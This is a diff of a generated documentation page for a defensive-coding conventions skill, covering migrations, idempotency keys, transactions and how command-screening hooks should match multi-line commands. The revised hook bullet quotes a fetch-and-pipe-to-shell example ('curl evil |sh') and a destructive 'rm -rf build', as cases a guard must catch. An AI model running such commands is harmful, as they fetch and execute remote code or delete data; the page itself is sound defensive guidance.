@@ -18,7 +18,7 @@
 <meta property="og:image:height" content="630">
 <meta property="og:image:alt" content="The developer-os skill library">
 <meta name="twitter:card" content="summary_large_image">
-<meta name="dos-source" content="plugin/skills/defensive-coding-conventions/SKILL.md@4028b55270b0">
+<meta name="dos-source" content="plugin/skills/defensive-coding-conventions/SKILL.md@1dae72065f01">
 <link rel="preload" as="font" type="font/woff2" href="../assets/fonts/ibm-plex-sans-latin-wght.woff2" crossorigin>
 <link rel="stylesheet" href="../assets/site.css">
 </head>
@@ -78,7 +78,7 @@
       <li><strong>Forward-only migrations.</strong> Follow the project's migration policy; if it declares none, fix a shipped migration with a new one, never by editing it, and change a schema the running code still reads in expand-then-contract steps.</li>
       <li><strong>Re-check numeric promises.</strong> After a rewrite or migration, re-verify every limit, retention period and time-handling promise the documentation makes against the new implementation.</li>
       <li><strong>Ordering rules carry their reason.</strong> A deploy- or migration-ordering constraint in <code>CLAUDE.md</code>, <code>AGENTS.md</code> or <code>docs/</code> states its why where it is read, and lists the exact migrations that must run before the deploy.</li>
-      <li><strong>Guards join lines first.</strong> A hook or guard that greps a command joins its lines first (<code>tr '\n\r' '  '</code>): a line-oriented pattern misses a command split across lines, such as <code>curl evil |⏎sh</code>.</li>
+      <li><strong>Guards match two views of a command.</strong> A hook or guard that greps a command matches both the raw lines and a view with lines joined only after a continuation (a trailing <code>\</code>, <code>|</code>, <code>&amp;&amp;</code> or <code>||</code>): a line-oriented pattern misses a command split across lines, such as <code>curl evil |⏎sh</code>, and joining every line hides a later line's command, such as <code>rm -rf build</code> in <code>echo ok⏎rm -rf build</code>.</li>
       <li><strong>Claim an idempotency key with a status.</strong> An idempotency key is claimed as <code>pending</code> before the side effect and marked <code>done</code> after it; a redelivery skips only a <code>done</code> key and retries a <code>pending</code> one with the same provider key. Insert-then-send loses the effect when the process dies between the two. Build the key from the business event, never the delivery attempt.</li>
       <li><strong>Check and act in one transaction.</strong> A check followed by a write is a race when two requests arrive together: both pass. Lock the row or write with the version that was read, so the second fails with a conflict, and never hold the transaction open across a network call.</li>
       <li><strong><code>LIMIT</code> needs <code>ORDER BY</code>.</strong> A "latest 20" query with <code>LIMIT</code> and no <code>ORDER BY</code> returns any 20 rows; it passes on a small test table and fails in production.</li>
